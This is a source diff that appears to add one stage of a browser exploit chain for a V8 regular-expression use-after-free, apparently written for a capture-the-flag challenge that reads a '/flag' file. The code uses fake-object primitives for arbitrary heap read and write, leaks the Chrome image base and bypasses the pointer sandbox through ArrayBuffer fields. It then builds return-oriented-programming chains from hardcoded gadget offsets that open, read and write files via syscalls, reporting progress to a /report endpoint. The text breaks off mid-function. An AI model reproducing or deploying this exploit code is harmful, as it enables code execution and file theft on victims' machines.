@@ -1,0 +1,2258 @@
+"use strict";
+
+try {
+  fetch("/report", {
+    method: "POST",
+    body: JSON.stringify({
+      title: "REGEXP_UAF_LEAN_STAGE_TOP",
+      data: {hasCtx: !!window.__regexpMiniCtx},
+      href: location.href,
+      ua: navigator.userAgent,
+    }),
+    keepalive: true,
+  });
+} catch (_) {}
+
+(async function() {
+  const ctx = window.__regexpMiniCtx;
+  if (!ctx) return;
+  await ctx.report("REGEXP_UAF_LEAN_STAGE_ENTER", {});
+  const {
+    params, i2f, f2i, u2f, hex, report, master, victim,
+    PACKED_DOUBLE_ELEMENTS, EMPTY_PROPERTIES, SIZE, addr_of, fake_obj,
+  } = ctx;
+
+  function arg(name, fallback) {
+    const raw = params.get(name);
+    return raw === null ? fallback : Number(BigInt(raw));
+  }
+
+  function argBig(name, fallback) {
+    const raw = params.get(name);
+    return raw === null ? BigInt(fallback) : BigInt(raw);
+  }
+
+  const mode = params.get("mode") || "trigger";
+  const stageWarm = arg("warm", 1000);
+  const entry = argBig("entry", params.get("val") || "0x414243444546");
+  const promiseReactionsOffset = arg("poff", 0x0c);
+  const fulfillHandlerOffset = arg("handler", 0x10);
+  const elementsOffset = arg("eoff", 0x08);
+  const PUSH_CODE_RAW = 0x001b9660n;
+  const PUSH_ENTRY_STATIC = 0x06a4d840n;
+  const ropStyle = params.get("ropstyle") || "rawplus";
+  const imageBaseAdjust = argBig("baseadj", "0x0") - argBig("baseadjneg", "0x0");
+  const entrySkew = argBig("entryskew", "0") - argBig("entrysub", "0");
+  const SANDBOX_PTR_SHIFT = 24n;
+    const G = {
+    pop_rdi: 0x02f96209n,
+    pop_rsi: 0x02faf31bn,
+    pop_rdx: 0x03004c52n,
+    pop_rdx_pop_rcx: 0x04d11b82n,
+    pop_rax: 0x02f941d9n,
+    push_rsp_pop_rdx: 0x0ab3e3e4n,
+    add_rdi_rsi: 0x06b30282n,
+    add_rsi_r14: 0x0687cabcn,
+    add_rsi_rdx: 0x06b41cbcn,
+    mov_esi_edx: 0x06329c73n,
+    mov_esi_esi: 0x03572ab1n,
+    mov_rsp_rax: 0x06a7f321n,
+    lea_rsp_rsi: 0x04374e16n,
+    add_rsp_8: 0x038c405fn,
+    add_rsp_18: 0x06a6ff8dn,
+    add_rsp_108: 0x06a76e4en,
+    add_rsp_448: 0x06bc71c0n,
+    add_rsp_c58: 0x06bcad10n,
+    push_rdi_pop_rsp: 0x040be12dn,
+    push_rcx_pop_rsp: 0x0281bd37n,
+    jmp_qword_rsi: 0x006ad249n,
+    call_qword_rsi: 0x001eb271n,
+    push_qword_rsi_ret: 0x06045578n,
+    push_rsp_pop_rdi: 0x041e7355n,
+    xchg_eax_edi: 0x02f912f6n,
+    write_plt: 0x0ff62570n,
+    read_plt: 0x0ff62080n,
+    open64_plt: 0x0ff62070n,
+    exit_plt: 0x0ff62510n,
+    syscall_ret: 0x040a9477n,
+  };
+  const rop0 = argBig("rop0", "0x4141414142424242");
+  const rop1 = argBig("rop1", "0x4343434344444444");
+  const rop2 = argBig("rop2", "0x4545454546464646");
+
+  function fastReport(title, data = {}) {
+    try {
+      const body = JSON.stringify({title, data, href: location.href, ua: navigator.userAgent});
+      if (!navigator.sendBeacon || !navigator.sendBeacon("/report", body)) {
+        fetch("/report", {method: "POST", body, keepalive: true});
+      }
+    } catch (_) {}
+  }
+
+  function heap_read(location) {
+    master[0] = u2f(PACKED_DOUBLE_ELEMENTS, EMPTY_PROPERTIES);
+    master[1] = u2f(Number((BigInt(location) - 0x8n) & 0xffffffffn), SIZE);
+    return f2i(victim[0]);
+  }
+
+  function heap_write(location, value) {
+    master[0] = u2f(PACKED_DOUBLE_ELEMENTS, EMPTY_PROPERTIES);
+    master[1] = u2f(Number((BigInt(location) - 0x8n) & 0xffffffffn), SIZE);
+    victim[0] = i2f(BigInt(value));
+  }
+
+  function read32(location) {
+    return BigInt(Number(heap_read(BigInt(location)) & 0xffffffffn) >>> 0);
+  }
+
+  function read_tagged(obj, offset) {
+    return read32(BigInt(obj) + BigInt(offset));
+  }
+
+  function read64raw(raw) {
+    return heap_read(BigInt(raw) + 1n);
+  }
+
+  function chromeImageBase() {
+    if (params.has("imgbase")) return argBig("imgbase", "0");
+    if ((params.get("basemethod") || "") === "stable") {
+      return stableRead64Raw(PUSH_CODE_RAW + 0x18n) - PUSH_ENTRY_STATIC + imageBaseAdjust;
+    }
+    return read64raw(PUSH_CODE_RAW + 0x18n) - PUSH_ENTRY_STATIC + imageBaseAdjust;
+  }
+
+  function ropLocation(taggedBase, index) {
+    const loc = BigInt(taggedBase) + BigInt(index) * 8n;
+    if (ropStyle === "tagged") return loc;
+    if (ropStyle === "rawplus") return loc + 1n;
+    throw new Error("unknown ropstyle " + ropStyle);
+  }
+
+  function writeChain(taggedBase, chain, limitOverride) {
+    const limit = limitOverride !== undefined
+      ? Math.max(0, Math.min(chain.length, Number(limitOverride)))
+      : params.has("writelimit")
+      ? Math.max(0, Math.min(chain.length, arg("writelimit", chain.length)))
+      : chain.length;
+    for (let i = 0; i < limit; ++i) {
+      heap_write(ropLocation(taggedBase, i), BigInt(chain[i]));
+    }
+  }
+
+  function writeUnalignedRetChain(taggedBase, chain, limitOverride) {
+    const words = chain.map((word) => BigInt(word));
+    const limit = limitOverride !== undefined
+      ? Math.max(0, Math.min(words.length, Number(limitOverride)))
+      : params.has("writelimit")
+      ? Math.max(0, Math.min(words.length, arg("writelimit", words.length)))
+      : words.length;
+    for (let i = 0; i <= limit; ++i) {
+      const prevHigh = i > 0 ? ((words[i - 1] >> 56n) & 0xffn) : 0n;
+      const curLow56 = i < words.length ? (words[i] & 0x00ffffffffffffffn) : 0n;
+      const location = ropLocation(taggedBase, i);
+      const value = (curLow56 << 8n) | prevHigh;
+      if (params.get("tracewrites") === "1") {
+        fastReport("REGEXP_UAF_LATEPIVOT_WRITE_TRACE", {
+          i,
+          location: hex(location),
+          value: hex(value),
+        });
+      }
+      heap_write(location, value);
+      if (params.get("tracewrites") === "1" && params.get("traceafter") === "1") {
+        fastReport("REGEXP_UAF_LATEPIVOT_WRITE_AFTER", {
+          i,
+          location: hex(location),
+        });
+      }
+    }
+  }
+
+  function sandboxPointerEncode(ptr) {
+    return (BigInt(ptr) << SANDBOX_PTR_SHIFT) & 0xffffffffffffffffn;
+  }
+
+  function stableRead64Raw(target, fieldName) {
+    const scratchAb = new ArrayBuffer(0x80);
+    const scratchDv = new DataView(scratchAb);
+    const scratchU8 = new Uint8Array(scratchAb);
+    const abPtr = addr_of(scratchAb);
+    const dvPtr = addr_of(scratchDv);
+    const u8Ptr = addr_of(scratchU8);
+    if (!window.__leanStableReadKeep) window.__leanStableReadKeep = [];
+    window.__leanStableReadKeep.push(scratchAb, scratchDv, scratchU8);
+    const fieldLoc = stableFieldLocation(fieldName || params.get("stablefield") || "ab24", abPtr, dvPtr, u8Ptr);
+    heap_write(fieldLoc, sandboxPointerEncode(target));
+    return scratchDv.getBigUint64(0, true);
+  }
+
+  function stableFieldLocation(name, abPtr, dvPtr, u8Ptr) {
+    const fields = {
+      ab23: [abPtr, 0x23],
+      ab24: [abPtr, 0x24],
+      ab25: [abPtr, 0x25],
+      ab28: [abPtr, 0x28],
+      ab2c: [abPtr, 0x2c],
+      dv27: [dvPtr, 0x27],
+      dv28: [dvPtr, 0x28],
+      dv29: [dvPtr, 0x29],
+      dv2c: [dvPtr, 0x2c],
+      u82f: [u8Ptr, 0x2f],
+      u830: [u8Ptr, 0x30],
+      u831: [u8Ptr, 0x31],
+      u834: [u8Ptr, 0x34],
+    };
+    const entry = fields[name || "ab24"];
+    if (!entry) throw new Error("unknown stablefield " + name);
+    return BigInt(entry[0]) + BigInt(entry[1]);
+  }
+
+  function stableTargetPointer(name, elements, ropElements) {
+    const targetName = name || "rop";
+    const targetBias = argBig("stabletargetbias", argBig("pivotoff", "0x100"));
+    if (targetName === "rop" || targetName === "ropelements") return BigInt(ropElements) + targetBias;
+    if (targetName === "elements") return BigInt(elements) + targetBias;
+    if (targetName === "raw") return argBig("stableaddr", "0");
+    throw new Error("unknown stabletarget " + targetName);
+  }
+
+  function runStableWriterProbe(before, elements) {
+    const scratchAb = new ArrayBuffer(arg("stablebuf", 0x400));
+    const scratchDv = new DataView(scratchAb);
+    const scratchU8 = new Uint8Array(scratchAb);
+    for (let i = 0; i < scratchU8.length; ++i) scratchU8[i] = (0x61 + (i & 0xf)) & 0xff;
+    scratchDv.setBigUint64(0, 0x6867666564636261n, true);
+
+    const abPtr = addr_of(scratchAb);
+    const dvPtr = addr_of(scratchDv);
+    const u8Ptr = addr_of(scratchU8);
+    window.__leanStableKeep = [scratchAb, scratchDv, scratchU8];
+
+    const stableField = params.get("stablefield") || "ab24";
+    const target = stableTargetPointer(params.get("stabletarget"), elements, ropElements);
+    const fieldLoc = stableFieldLocation(stableField, abPtr, dvPtr, u8Ptr);
+    const marker = argBig("stablemarker", "0x5152535455565758");
+    const writeOff = arg("stablewriteoff", 0);
+    const oldField = heap_read(fieldLoc);
+    const beforeTarget = heap_read(target);
+    const beforeTargetPlus1 = heap_read(target + 1n);
+    const encoded = sandboxPointerEncode(target - BigInt(writeOff));
+    heap_write(fieldLoc, encoded);
+
+    let setResult = "ok";
+    let dv0 = "unset";
+    let afterTarget = 0n;
+    let afterTargetPlus1 = 0n;
+    try {
+      scratchDv.setBigUint64(writeOff, marker, true);
+      dv0 = hex(scratchDv.getBigUint64(0, true));
+    } catch (error) {
+      setResult = String(error && error.stack || error);
+    }
+    try { afterTarget = heap_read(target); } catch (_) { afterTarget = 0xffffffffffffffffn; }
+    try { afterTargetPlus1 = heap_read(target + 1n); } catch (_) { afterTargetPlus1 = 0xffffffffffffffffn; }
+
+    const data = {
+      ...before,
+      stableField,
+      fieldLoc: hex(fieldLoc),
+      oldField: hex(oldField),
+      encoded: hex(encoded),
+      scratchAb: hex(abPtr),
+      scratchDv: hex(dvPtr),
+      scratchU8: hex(u8Ptr),
+      target: hex(target),
+      marker: hex(marker),
+      writeOff,
+      setResult,
+      dv0,
+      beforeTarget: hex(beforeTarget),
+      beforeTargetPlus1: hex(beforeTargetPlus1),
+      afterTarget: hex(afterTarget),
+      afterTargetPlus1: hex(afterTargetPlus1),
+      directHit: afterTarget === marker,
+      plusOneHit: afterTargetPlus1 === marker,
+    };
+    fastReport(data.directHit || data.plusOneHit
+      ? "REGEXP_UAF_STABLEWRITER_PROOF"
+      : "REGEXP_UAF_STABLEWRITER_FAIL", data);
+  }
+
+  function runStableBaseProbe(before) {
+    const target = argBig("baseraw", PUSH_CODE_RAW + 0x18n);
+    let result = {ok: false, target: hex(target)};
+    try {
+      const leaked = stableRead64Raw(target, params.get("basefield") || params.get("stablefield") || "ab24");
+      result = {
+        ok: true,
+        target: hex(target),
+        leaked: hex(leaked),
+        imageBase: hex(leaked - PUSH_ENTRY_STATIC + imageBaseAdjust),
+        entryStatic: hex(PUSH_ENTRY_STATIC),
+        imageBaseAdjust: hex(imageBaseAdjust),
+      };
+    } catch (error) {
+      result = {
+        ok: false,
+        target: hex(target),
+        error: String(error && error.stack || error),
+      };
+    }
+    fastReport(result.ok ? "REGEXP_UAF_STABLE_BASE_PROOF" : "REGEXP_UAF_STABLE_BASE_FAIL", {
+      ...before,
+      ...result,
+    });
+  }
+
+  function createStableChainSpec(label, pivot, chain) {
+    const size = Math.max(arg("stablebuf", 0x400), chain.length * 8 + 0x20);
+    const scratchAb = new ArrayBuffer(size);
+    const scratchDv = new DataView(scratchAb);
+    const scratchU8 = new Uint8Array(scratchAb);
+    for (let i = 0; i < Math.min(scratchU8.length, 0x40); ++i) {
+      scratchU8[i] = (0x41 + (i & 0xf)) & 0xff;
+    }
+
+    const abPtr = addr_of(scratchAb);
+    const dvPtr = addr_of(scratchDv);
+    const u8Ptr = addr_of(scratchU8);
+    if (!window.__leanStableChainKeep) window.__leanStableChainKeep = [];
+    window.__leanStableChainKeep.push(scratchAb, scratchDv, scratchU8);
+
+    const stableField = params.get("stablefield") || "ab24";
+    const fieldLoc = stableFieldLocation(stableField, abPtr, dvPtr, u8Ptr);
+    const writeOff = arg("stablewriteoff", 0);
+    const encoded = sandboxPointerEncode(BigInt(pivot) - BigInt(writeOff));
+    return {
+      label,
+      stable: true,
+      pivot: BigInt(pivot),
+      chain,
+      scratchDv,
+      stableField,
+      fieldLoc,
+      encoded,
+      writeOff,
+      scratchAb: abPtr,
+      scratchDvPtr: dvPtr,
+      scratchU8: u8Ptr,
+    };
+  }
+
+  function writeStableRawChain(chainSpec) {
+    const beforeField = heap_read(chainSpec.fieldLoc);
+    heap_write(chainSpec.fieldLoc, chainSpec.encoded);
+    const limit = chainSpec.limit !== undefined
+      ? Math.max(0, Math.min(chainSpec.chain.length, Number(chainSpec.limit)))
+      : params.has("writelimit")
+      ? Math.max(0, Math.min(chainSpec.chain.length, arg("writelimit", chainSpec.chain.length)))
+      : chainSpec.chain.length;
+    for (let i = 0; i < limit; ++i) {
+      chainSpec.scratchDv.setBigUint64(chainSpec.writeOff + i * 8, BigInt(chainSpec.chain[i]), true);
+    }
+    const proofWords = Math.min(limit, 4);
+    const proof = chainSpec.chain.slice(0, proofWords).map((_, i) => {
+      return hex(heap_read(chainSpec.pivot + 1n + BigInt(i) * 8n));
+    });
+    return {
+      proof,
+      limit,
+      beforeField: hex(beforeField),
+      encoded: hex(chainSpec.encoded),
+      fieldLoc: hex(chainSpec.fieldLoc),
+      stableField: chainSpec.stableField,
+      writeOff: chainSpec.writeOff,
+      scratchAb: hex(chainSpec.scratchAb),
+      scratchDv: hex(chainSpec.scratchDvPtr),
+      scratchU8: hex(chainSpec.scratchU8),
+    };
+  }
+
+  function probeChainWord(index, fallback, pivot, elements) {
+    const raw = params.get(`chain${index}`);
+    if (raw === null) return BigInt(fallback);
+    const delta = argBig(`chain${index}delta`, "0x0");
+    const low = argBig(`chain${index}lo`, `0x${(0x22222222 + index).toString(16)}`);
+    const high = argBig(`chain${index}hi`, `0x${(0x51510000 + index).toString(16)}`);
+    const tag = argBig(`chain${index}tag`, "0x55") & 0xffn;
+    if (raw === "pivot") return (BigInt(pivot) + delta) & 0xffffffffffffffffn;
+    if (raw === "pivot_hi") {
+      return (((BigInt(pivot) + delta) & 0xffffffffn) << 32n) | (low & 0xffffffffn);
+    }
+    if (raw === "pivot_lo") {
+      return ((high & 0xffffffffn) << 32n) | ((BigInt(pivot) + delta) & 0xffffffffn);
+    }
+    if (raw === "pivot_ptr8") {
+      return (((BigInt(pivot) + delta) & 0xffffffffn) << 8n) | tag;
+    }
+    if (raw === "elements" && elements !== undefined) {
+      return (BigInt(elements) + delta) & 0xffffffffffffffffn;
+    }
+    if (raw === "elements_hi" && elements !== undefined) {
+      return (((BigInt(elements) + delta) & 0xffffffffn) << 32n) | (low & 0xffffffffn);
+    }
+    if (raw === "elements_lo" && elements !== undefined) {
+      return ((high & 0xffffffffn) << 32n) | ((BigInt(elements) + delta) & 0xffffffffn);
+    }
+    if (raw === "elements_ptr8" && elements !== undefined) {
+      return (((BigInt(elements) + delta) & 0xffffffffn) << 8n) | tag;
+    }
+    return BigInt(raw);
+  }
+
+  function buildProbeChain(expectedIp, pivot, elements) {
+    if (params.get("single") === "1") return [expectedIp];
+    const count = Math.max(3, arg("chainn", 3));
+    const chain = new Array(count).fill(0n);
+    chain[0] = probeChainWord(0, expectedIp, pivot, elements);
+    for (let i = 1; i < count; ++i) {
+      const fallback = i === 1 ? 0x1111111122222222n :
+        i === 2 ? 0x3333333344444444n :
+        (0x5151000000000000n + BigInt(i));
+      chain[i] = probeChainWord(i, fallback, pivot, elements);
+    }
+    return chain;
+  }
+
+  let latePivotChain = null;
+  let latePivotProof = [];
+  let resumeCallArgs = null;
+  let ropElements = 0n;
+
+  function stackOff(index) {
+    return BigInt(index - 1) * 8n;
+  }
+
+  function emitStackRelativeRsi(chain, index, targetOff, abs) {
+    chain[index] = abs(G.pop_rsi);
+    chain[index + 1] = BigInt(targetOff) - stackOff(index + 3);
+    chain[index + 2] = abs(G.push_rsp_pop_rdx);
+    chain[index + 3] = abs(G.add_rsi_rdx);
+    return index + 4;
+  }
+
+  function emitStackRelativeRsiClean(chain, index, targetOff, abs) {
+    const delta32 = (BigInt(targetOff) - stackOff(index + 4) - 0x01000000n) & 0xffffffffn;
+    chain[index] = abs(G.pop_rsi);
+    chain[index + 1] = delta32;
+    chain[index + 2] = abs(G.mov_esi_esi);
+    chain[index + 3] = abs(G.push_rsp_pop_rdx);
+    chain[index + 4] = abs(G.add_rsi_rdx);
+    return index + 5;
+  }
+
+  function emitCageRelativeRsiClean(chain, index, targetCompressed, abs) {
+    if (index === 0 && params.get("noguard") !== "1") {
+      chain[index++] = abs(G.pop_rdi);
+      chain[index++] = 0n;
+    }
+    chain[index] = abs(G.pop_rdx);
+    chain[index + 1] = BigInt(targetCompressed) & 0xffffffffn;
+    chain[index + 2] = abs(G.mov_esi_edx);
+    chain[index + 3] = abs(G.add_rsi_r14);
+    return index + 4;
+  }
+
+  function emitCageStackRsi(chain, index, pivot, targetOff, abs) {
+    return emitCageRelativeRsiClean(chain, index, BigInt(pivot) + BigInt(targetOff), abs);
+  }
+
+  function buildFlagChain(abs) {
+    const chain = new Array(64).fill(0n);
+    const pathIndex = arg("pathidx", 30);
+    const bufIndex = arg("bufidx", 25);
+    const pathOff = stackOff(pathIndex);
+    const bufOff = stackOff(bufIndex);
+    const pathAdjust = pathOff - stackOff(1);
+
+    chain[0] = abs(G.push_rsp_pop_rdi);
+    chain[1] = abs(G.pop_rsi);
+    chain[2] = params.has("pathadjust") ? argBig("pathadjust", "0x0") : pathAdjust;
+    chain[3] = abs(G.add_rdi_rsi);
+    chain[4] = abs(G.pop_rsi);
+    chain[5] = 0n;
+    chain[6] = abs(G.open64_plt);
+    chain[7] = abs(G.xchg_eax_edi);
+
+    chain[8] = abs(G.pop_rsi);
+    chain[9] = bufOff - stackOff(11);
+    chain[10] = abs(G.push_rsp_pop_rdx);
+    chain[11] = abs(G.add_rsi_rdx);
+    chain[12] = abs(G.pop_rdx);
+    chain[13] = 0x100n;
+    chain[14] = abs(G.read_plt);
+
+    chain[15] = abs(G.pop_rdi);
+    chain[16] = 1n;
+    chain[17] = abs(G.pop_rsi);
+    chain[18] = bufOff - stackOff(20);
+    chain[19] = abs(G.push_rsp_pop_rdx);
+    chain[20] = abs(G.add_rsi_rdx);
+    chain[21] = abs(G.pop_rdx);
+    chain[22] = 0x100n;
+    chain[23] = abs(G.write_plt);
+    chain[24] = abs(G.exit_plt);
+    if (params.get("flagshort") === "1") {
+      chain[pathIndex] = 0x00000067616c662fn;
+      chain[pathIndex + 1] = 0n;
+    } else {
+      chain[pathIndex] = 0x6c662f67616c662fn;
+      chain[pathIndex + 1] = 0x0000000000006761n;
+    }
+    if (params.get("pathwrite") === "1") {
+      i = 0;
+      chain.fill(0n);
+      if (params.get("flagshort") === "1") {
+        chain[pathIndex] = 0x00000067616c662fn;
+        chain[pathIndex + 1] = 0n;
+      } else {
+        chain[pathIndex] = 0x6c662f67616c662fn;
+        chain[pathIndex + 1] = 0x0000000000006761n;
+      }
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 1n;
+      i = emitStackRelativeRsi(chain, i, pathOff, abs);
+      chain[i++] = abs(G.pop_rdx);
+      chain[i++] = params.get("flagshort") === "1" ? 5n : 10n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 1n;
+      chain[i++] = abs(G.syscall_ret);
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 60n;
+      chain[i++] = abs(G.syscall_ret);
+      return {
+        chain,
+        meta: {
+          syscallPathWrite: true,
+          chainEnd: i,
+          pathIndex,
+          pathOff: hex(pathOff),
+          pathWord0: hex(chain[pathIndex]),
+          pathWord1: hex(chain[pathIndex + 1]),
+        },
+      };
+    }
+    return {
+      chain,
+      meta: {
+        pathIndex,
+        bufIndex,
+        pathOff: hex(pathOff),
+        bufOff: hex(bufOff),
+        pathAdjust: hex(chain[2]),
+        pathWord0: hex(chain[pathIndex]),
+        pathWord1: hex(chain[pathIndex + 1]),
+        readBufAdjust: hex(chain[9]),
+        writeBufAdjust: hex(chain[18]),
+      },
+    };
+  }
+
+  function buildFlagSyscallChain(abs, pivot) {
+    const chain = new Array(arg("syswords", 72)).fill(0n);
+    const pathIndex = arg("pathidx", 48);
+    const bufIndex = arg("bufidx", 56);
+    const pathOff = stackOff(pathIndex + 1);
+    const bufOff = stackOff(bufIndex + 1);
+    const readLen = argBig("readlen", "0x80");
+    const writeLen = argBig("writelen", "0x80");
+    const writeFlagPath = () => {
+      if (params.get("flagshort") === "1") {
+        chain[pathIndex] = 0x00000067616c662fn;
+        chain[pathIndex + 1] = 0n;
+      } else {
+        chain[pathIndex] = 0x6c662f67616c662fn;
+        chain[pathIndex + 1] = 0x0000000000006761n;
+      }
+    };
+    let i = 0;
+
+    if (params.get("pathwrite") === "1") {
+      writeFlagPath();
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 1n;
+      i = emitCageStackRsi(chain, i, pivot, pathOff, abs);
+      chain[i++] = abs(G.pop_rdx);
+      chain[i++] = params.get("flagshort") === "1" ? 5n : 10n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 1n;
+      chain[i++] = abs(G.syscall_ret);
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 60n;
+      chain[i++] = abs(G.syscall_ret);
+      return {
+        chain,
+        meta: {
+          syscallPathWrite: true,
+          chainEnd: i,
+          pathIndex,
+          pathOff: hex(pathOff),
+          pathWord0: hex(chain[pathIndex]),
+          pathWord1: hex(chain[pathIndex + 1]),
+        },
+      };
+    }
+
+    if (params.get("sysopen") === "1") {
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      i = emitCageStackRsi(chain, i, pivot, pathOff, abs);
+      chain[i++] = abs(G.add_rdi_rsi);
+      chain[i++] = abs(G.pop_rsi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rdx);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 2n;
+      chain[i++] = abs(G.syscall_ret);
+    } else {
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0xffffffffffffff9cn;
+      i = emitCageStackRsi(chain, i, pivot, pathOff, abs);
+      chain[i++] = abs(G.pop_rdx);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 257n;
+      chain[i++] = abs(G.syscall_ret);
+    }
+    writeFlagPath();
+    if (params.get("aftermark") === "1") {
+      const msg = params.get("msg") || "ROP_AFTER_OPEN_MARKER_513144331\n";
+      const msgIndex = arg("msgidx", 64);
+      const msgWords = packAsciiWords(msg, 4);
+      const msgOff = stackOff(msgIndex + 1);
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 1n;
+      i = emitCageStackRsi(chain, i, pivot, msgOff, abs);
+      chain[i++] = abs(G.pop_rdx);
+      chain[i++] = BigInt(msg.length);
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 1n;
+      chain[i++] = abs(G.syscall_ret);
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = 0n;
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = 60n;
+      chain[i++] = abs(G.syscall_ret);
+      for (let j = 0; j < msgWords.length; ++j) chain[msgIndex + j] = msgWords[j];
+      return {
+        chain,
+        meta: {
+          syscallAfterOpenMarker: true,
+          sysopen: params.get("sysopen") === "1",
+          chainEnd: i,
+          pathIndex,
+          msgIndex,
+          pathOff: hex(pathOff),
+          msgOff: hex(msgOff),
+          pathWord0: hex(chain[pathIndex]),
+          pathWord1: hex(chain[pathIndex + 1]),
+          msg,
+        },
+      };
+    }
+    chain[i++] = abs(G.xchg_eax_edi);
+
+    i = emitCageStackRsi(chain, i, pivot, bufOff, abs);
+    chain[i++] = abs(G.pop_rdx);
+    chain[i++] = readLen;
+    chain[i++] = abs(G.pop_rax);
+    chain[i++] = 0n;
+    chain[i++] = abs(G.syscall_ret);
+
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = 1n;
+    i = emitCageStackRsi(chain, i, pivot, bufOff, abs);
+    chain[i++] = abs(G.pop_rdx);
+    chain[i++] = writeLen;
+    chain[i++] = abs(G.pop_rax);
+    chain[i++] = 1n;
+    chain[i++] = abs(G.syscall_ret);
+
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = 0n;
+    chain[i++] = abs(G.pop_rax);
+    chain[i++] = 60n;
+    chain[i++] = abs(G.syscall_ret);
+
+    writeFlagPath();
+    return {
+      chain,
+      meta: {
+        syscallFlag: true,
+        chainEnd: i,
+        pathIndex,
+        bufIndex,
+        pathOff: hex(pathOff),
+        bufOff: hex(bufOff),
+        pathWord0: hex(chain[pathIndex]),
+        pathWord1: hex(chain[pathIndex + 1]),
+        sysopen: params.get("sysopen") === "1",
+        readLen: hex(readLen),
+        writeLen: hex(writeLen),
+      },
+    };
+  }
+
+  function packAsciiWords(text, wordCount) {
+    const words = new Array(wordCount).fill(0n);
+    for (let i = 0; i < text.length; ++i) {
+      const wi = Math.floor(i / 8);
+      if (wi >= wordCount) break;
+      words[wi] |= BigInt(text.charCodeAt(i) & 0xff) << BigInt((i & 7) * 8);
+    }
+    return words;
+  }
+
+  function buildSyscallWriteChain(abs, pivot) {
+    const msg = params.get("msg") || "ROP_SYSCALL_MARKER_513144331\n";
+    const msgIndex = arg("msgidx", 15);
+    const msgWords = packAsciiWords(msg, 4);
+    const chain = new Array(arg("syswritewords", Math.max(20, msgIndex + msgWords.length + 1))).fill(0n);
+    const msgOff = stackOff(msgIndex + 1);
+    const outFd = argBig("fd", "1");
+    let i = 0;
+
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = 0n;
+    if (params.get("xchgfd") === "1") {
+      chain[i++] = abs(G.pop_rax);
+      chain[i++] = outFd;
+      chain[i++] = abs(G.xchg_eax_edi);
+    } else {
+      chain[i++] = abs(G.pop_rdi);
+      chain[i++] = outFd;
+    }
+    i = emitCageStackRsi(chain, i, pivot, msgOff, abs);
+    chain[i++] = abs(G.pop_rdx);
+    chain[i++] = BigInt(msg.length);
+    chain[i++] = abs(G.pop_rax);
+    chain[i++] = 1n;
+    if (params.get("precrash") === "1") {
+      chain[i++] = argBig("probecrash", "0x414243444546");
+      for (let j = 0; j < msgWords.length; ++j) chain[msgIndex + j] = msgWords[j];
+      return {
+        chain,
+        meta: {
+          syscallWrite: true,
+          preCrash: true,
+          fd: hex(outFd),
+          msgIndex,
+          msgOff: hex(msgOff),
+        },
+      };
+    }
+    chain[i++] = abs(G.syscall_ret);
+    if (params.get("crashafter") === "1") {
+      chain[i++] = argBig("probecrash", "0x414243444546");
+      for (let j = 0; j < msgWords.length; ++j) chain[msgIndex + j] = msgWords[j];
+      return {
+        chain,
+        meta: {
+          syscallWrite: true,
+          crashAfter: true,
+          fd: hex(outFd),
+          msgIndex,
+          msgOff: hex(msgOff),
+        },
+      };
+    }
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = 0n;
+    chain[i++] = abs(G.pop_rax);
+    chain[i++] = 60n;
+    chain[i++] = abs(G.syscall_ret);
+    for (let j = 0; j < msgWords.length; ++j) chain[msgIndex + j] = msgWords[j];
+    return {
+      chain,
+      meta: {
+        syscallWrite: true,
+        xchgfd: params.get("xchgfd") === "1",
+        fd: hex(outFd),
+        msg,
+        msgIndex,
+        msgOff: hex(msgOff),
+        msgWords: msgWords.map(hex),
+      },
+    };
+  }
+
+  function buildPltWriteChain(abs, pivot) {
+    const msg = params.get("msg") || "ROP_PLT_MARKER_513144331\n";
+    const msgIndex = arg("msgidx", 12);
+    const msgWords = packAsciiWords(msg, 4);
+    const chain = new Array(arg("pltwritewords", Math.max(12, msgIndex + msgWords.length))).fill(0n);
+    const msgOff = stackOff(msgIndex + 1);
+    const outFd = argBig("fd", "1");
+    let i = 0;
+
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = 0n;
+    chain[i++] = abs(G.pop_rdi);
+    chain[i++] = outFd;
+    i = emitCageStackRsi(chain, i, pivot, msgOff, abs);
+    chain[i++] = abs(G.pop_rdx_pop_rcx);
+    chain[i++] = BigInt(msg.length);
+    chain[i++] = argBig("slot10fill", "0x515100000000000a");
+    if (params.get("precrash") === "1") {
+      chain[i++] = argBig("probecrash", "0x414243444546");
+    } else {
+      chain[i++] = abs(G.write_plt);
+      if (params.get("crashafter") === "1") {
+        chain[i++] = argBig("probecrash", "0x414243444546");
+      } else if (params.get("cleanexit") === "1") {
+        chain[i++] = abs(G.pop_rdi);
+        chain[i++] = 0n;
+        chain[i++] = abs(G.exit_plt);
+      }
+    }
+    for (let j = 0; j < msgWords.length; ++j) chain[msgIndex + j] = msgWords[j];
+    return {
+      chain,
+      meta: {
+        pltWrite: true,
+        preCrash: params.get("precrash") === "1",
+        crashAfter: params.get("crashafter") === "1",
+        fd: hex(outFd),
+        msg,
+        msgIndex,
+        msgOff: hex(msgOff),
+        msgWords: msgWords.map(hex),
+        chainEnd: i,
+      },
+    };
+  }
+
+  function buildPltWrite9Chains(abs, stageBase, dataBase) {
+    const msg = params.get("msg") || "ROP_PLT_MARKER_513144331\n";
+    const msgWords = packAsciiWords(msg, Math.max(1, Math.ceil(msg.length / 8)));
+    const outFd = argBig("fd", "1");
